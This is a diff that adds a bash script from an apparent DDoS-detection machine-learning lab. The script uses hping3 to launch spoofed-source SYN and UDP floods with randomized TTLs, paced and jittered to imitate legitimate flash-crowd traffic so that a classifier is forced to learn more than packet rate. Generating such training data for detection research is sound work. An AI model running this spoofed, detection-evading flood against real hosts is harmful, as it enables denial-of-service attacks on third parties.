@@ -1,0 +1,160 @@
+#!/bin/bash
+# Attacker machine: a distributed attack deliberately paced and shaped to
+# overlap Flash Crowd's own observed feature ranges, rather than sit in the
+# obviously-separable high-rate band every other attack variant in this
+# project occupies. Built in response to a real, verified finding: on the
+# existing training set, ewma_rate alone almost cleanly separates DDoS
+# (median 1247 pps) from Flash Crowd (83-567 pps, median 293), and
+# proto_ratio separates them further (DDoS median 0.039 vs Flash Crowd
+# 1.000). A shallow decision tree reaches 0.996 LOSO accuracy on rate alone,
+# which means the model has never had to learn anything past "is the rate
+# high." This script exists to force that.
+#
+# Two things it does differently from attack_mp_jittered:
+#
+# 1. Rate: paced per target to land inside Flash Crowd's own measured band
+#    (roughly 100-570 pps aggregate per victim), not flooded. Uses the same
+#    burst/pause jitter discipline as attack_mp_jittered so the timing
+#    signature isn't the tell either.
+# 2. Protocol mix: predominantly SYN (TCP), matching Flash Crowd's
+#    proto_ratio close to 1.0, instead of round-robin syn/udp/icmp. A real
+#    low-and-slow or rate-limited botnet attack is far more likely to look
+#    like a TCP-heavy client than an obvious multi-protocol flood; the
+#    existing attack variants never test that.
+#
+# TTL is randomized per source (--ttl), deliberately synthetic: this lab's
+# traffic is single-hop for every class, so ttl_variance reads exactly 0.0
+# for all 40,945 rows in the existing training set regardless of class, a
+# completely dead feature (confirmed: RF assigns it 0.0000 importance).
+# Real spoofed/amplified/botnet traffic typically shows higher TTL variance
+# than organic single-source-type clients; injecting that here is the only
+# way this lab can give the model a real signal to learn from for a feature
+# that already has a stated purpose (V7's own design rationale) it has
+# never been able to exercise.
+#
+# This capture is meant to be recorded standalone (--train-csv), not merged
+# into the existing training set until LOSO-alone and cross-generalization
+# checks (train on old, test on this; train on this, test on old) show
+# whether it actually helps. See docs/known-gaps.md and STATUS.md.
+#
+# Usage: sudo ./attack_overlap [targets_file] [source_ips_file] [duration_seconds]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-150}"
+
+if [[ ! -f "$TARGETS_FILE" ]] || [[ ! -f "$SOURCES_FILE" ]]; then
+    echo "Missing $TARGETS_FILE or $SOURCES_FILE" >&2
+    exit 1
+fi
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t SOURCES < "$SOURCES_FILE"
+
+# 90% SYN, 10% UDP: overwhelmingly TCP, matching Flash Crowd's own
+# proto_ratio concentration, not the even three-way split every other
+# attack variant here uses. Weight by index mod 10 rather than mod 3.
+PIDS=()
+i=0
+
+# TTL handling: by default, roughly 25% of runs run in natural lab mode
+# (uniform default TTL 64 across all sources, so ttl_variance remains 0.0),
+# while ~75% inject multi-hop OS base TTL diversity.
+# Override via TTL_MODE=natural or TTL_MODE=randomized.
+TTL_MODE="${TTL_MODE:-auto}"
+if [[ "$TTL_MODE" == "natural" ]] || [[ "$TTL_MODE" == "auto" && $((RANDOM % 4)) -eq 0 ]]; then
+    NATURAL_TTL=1
+    echo "[$(date -u +'%Y-%m-%d %H:%M:%S UTC')] TTL mode: natural (flat lab default TTL 64, variance will remain 0)"
+else
+    NATURAL_TTL=0
+    echo "[$(date -u +'%Y-%m-%d %H:%M:%S UTC')] TTL mode: randomized diversity (multi-hop OS bases)"
+fi
+
+# Common real-world OS/hop-count TTL starting values (Linux 64, older
+# Linux/Solaris 255, Windows 128, some network gear 60), each then
+# decremented by a random small hop count (0-8) the way a real multi-hop
+# path would, so no two sources share an identical TTL and no single value
+# dominates the distribution the way a single flat default would.
+# In natural mode, all sources return 64 so variance is exactly 0.
+ttl_for_source() {
+    if [[ "$NATURAL_TTL" -eq 1 ]]; then
+        echo 64
+        return
+    fi
+    local bases=(64 128 255 60)
+    local base=${bases[$((RANDOM % 4))]}
+    local hops=$((RANDOM % 9))
+    echo $((base - hops))
+}
+
+# Paced to land inside Flash Crowd's own measured band per target
+# (roughly 100-570 pps aggregate, this project's own training set), split
+# across however many sources are assigned to that target, not flooded.
+# Same on/off burst jitter discipline as attack_mp_jittered, so timing
+# shape isn't the tell either.
+overlap_flood() {
+    local src="$1" dst_ip="$2" dst_port="$3" proto="$4" ttl="$5" per_source_pps="$6"
+    sleep "$(( RANDOM % 8 ))"
+    while true; do
+        burst_secs=$(( (RANDOM % 9) + 3 ))              # 3-12s on
+        interval_us=$(( 1000000 / per_source_pps ))
+        count=$(( burst_secs * per_source_pps ))
+        case "$proto" in
+            syn)
+                hping3 -S -p "$dst_port" -a "$src" --ttl "$ttl" -i "u${interval_us}" -c "$count" "$dst_ip" \
+                    >> "/tmp/overlap_${src}_syn.log" 2>&1 || true
+                ;;
+            udp)
+                hping3 --udp -p "$dst_port" -a "$src" --ttl "$ttl" -i "u${interval_us}" -c "$count" "$dst_ip" \
+                    >> "/tmp/overlap_${src}_udp.log" 2>&1 || true
+                ;;
+        esac
+        sleep "$(( (RANDOM % 5) + 1 ))"                  # 1-5s off
+    done
+}
+
+# Count how many sources land on each target first, so the per-source pps
+# can be sized to keep the target's own aggregate inside Flash Crowd's band
+# regardless of how many sources it happens to draw.
+declare -A TARGET_SOURCE_COUNT
+for src in "${SOURCES[@]}"; do
+    target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
+    TARGET_SOURCE_COUNT["$target"]=$(( ${TARGET_SOURCE_COUNT["$target"]:-0} + 1 ))
+    i=$((i + 1))
+done
+
+# Aggregate target: the midpoint of Flash Crowd's observed band (293 pps),
+# not the edges, so jitter in either direction still stays inside it.
+TARGET_AGGREGATE_PPS=293
+
+i=0
+for src in "${SOURCES[@]}"; do
+    target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
+    dst_ip="${target%%:*}"
+    dst_port="${target##*:}"
+    n_sources="${TARGET_SOURCE_COUNT[$target]}"
+    per_source_pps=$(( TARGET_AGGREGATE_PPS / n_sources ))
+    [[ "$per_source_pps" -lt 1 ]] && per_source_pps=1
+
+    if [ $((i % 10)) -lt 9 ]; then
+        proto="syn"
+    else
+        proto="udp"
+    fi
+    ttl=$(ttl_for_source)
+
+    overlap_flood "$src" "$dst_ip" "$dst_port" "$proto" "$ttl" "$per_source_pps" &
+    PIDS+=($!)
+
+    i=$((i + 1))
+done
+
+echo "Started ${#PIDS[@]} rate-overlapped workers across ${#TARGETS[@]} targets, ~90/10 SYN/UDP, randomized TTL, aggregate target ~${TARGET_AGGREGATE_PPS} pps per victim."
+echo "Running for ${DURATION}s..."
+sleep "$DURATION"
+
+echo "Stopping flood..."
+kill "${PIDS[@]}" 2>/dev/null || true
+pkill -P "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
